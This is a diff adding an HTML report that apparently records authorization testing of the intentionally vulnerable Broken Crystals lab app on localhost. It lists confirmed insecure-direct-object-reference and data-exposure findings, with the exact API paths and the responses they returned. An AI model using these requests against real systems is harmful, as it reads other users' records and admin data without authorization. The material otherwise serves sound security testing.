@@ -1,0 +1,63 @@
+<!doctype html><html><head><meta charset="utf-8">
+<title>Broken Crystals authz PoC</title><style>
+ body {background:#101418;color:#e6edf3;font:14px/1.5 system-ui;padding:32px;}
+ h1 {margin:0 0 4px;} .sub {color:#9aa7b4;margin-bottom:20px;}
+ .card {background:#161b22;border:1px solid #30363d;border-radius:8px;
+        padding:14px 16px;margin:12px 0;}
+ .card.critical {border-left:5px solid #f85149;}
+ .card.high {border-left:5px solid #d29922;}
+ .row {display:flex;gap:10px;align-items:center;}
+ .badge {font-size:11px;font-weight:700;padding:2px 7px;border-radius:4px;
+          background:#f85149;color:#fff;}
+ .badge.high {background:#d29922;color:#000;}
+ .state {margin-left:auto;color:#3fb950;font-weight:600;font-size:12px;}
+ .meta {color:#9aa7b4;margin:6px 0;} code {color:#79c0ff;}
+ pre {background:#0d1117;border:1px solid #21262d;border-radius:6px;
+       padding:10px;white-space:pre-wrap;margin:8px 0 0;max-height:160px;}
+</style></head><body>
+<h1>Broken Crystals — multi-identity authorization</h1>
+<div class="sub">Target: http://127.0.0.1:3000 &nbsp;|&nbsp; captured 2026-12-09 10:19:08
+ &nbsp;|&nbsp; admin/user seeded lab accounts; card and phone values redacted</div>
+
+        <section class="card critical">
+          <div class="row"><span class="badge critical">access-control</span>
+            <strong>Owner reads own record</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">GET <code>/api/v2/userinfo/admin</code>
+            &nbsp; HTTP 200 (expected 200)</div>
+          <pre>{"email":"admin","firstName":"admin","lastName":"admin","company":"Brightsec"}</pre>
+        </section>
+        <section class="card critical">
+          <div class="row"><span class="badge critical">access-control</span>
+            <strong>User token reads admin record</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">GET <code>/api/v2/userinfo/admin</code>
+            &nbsp; HTTP 200 (expected 200)</div>
+          <pre>{"email":"admin","firstName":"admin","lastName":"admin","company":"Brightsec"}</pre>
+        </section>
+        <section class="card critical">
+          <div class="row"><span class="badge critical">access-control</span>
+            <strong>Anonymous request is denied</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">GET <code>/api/v2/userinfo/admin</code>
+            &nbsp; HTTP 403 (expected 403)</div>
+          <pre>{"statusCode":403,"message":"Forbidden resource","error":"Forbidden"}</pre>
+        </section>
+        <section class="card high">
+          <div class="row"><span class="badge high">exposure</span>
+            <strong>Anonymous full user record</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">GET <code>/api/users/fullinfo/admin</code>
+            &nbsp; HTTP 200 (expected 200)</div>
+          <pre>{"createdAt":"2026-12-09T08:02:43.000Z","updatedAt":"2026-12-09T08:02:43.000Z","email":"admin","firstName":"admin","lastName":"admin","company":"Brightsec","cardNumber":"[REDACTED]","phoneNumber":"[REDACTED]"}</pre>
+        </section>
+        <section class="card critical">
+          <div class="row"><span class="badge critical">access-control</span>
+            <strong>User reads admin permission flag</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">GET <code>/api/users/one/admin/adminpermission</code>
+            &nbsp; HTTP 200 (expected 200)</div>
+          <pre>{"isAdmin":true}</pre>
+        </section>
+        <section class="card critical">
+          <div class="row"><span class="badge critical">access-control</span>
+            <strong>User reads admin by numeric id</strong><span class="state">CONFIRMED</span></div>
+          <div class="meta">GET <code>/api/users/id/1</code>
+            &nbsp; HTTP 200 (expected 200)</div>
+          <pre>{"email":"admin","firstName":"admin","lastName":"admin","company":"Brightsec"}</pre>
+        </section></body></html>
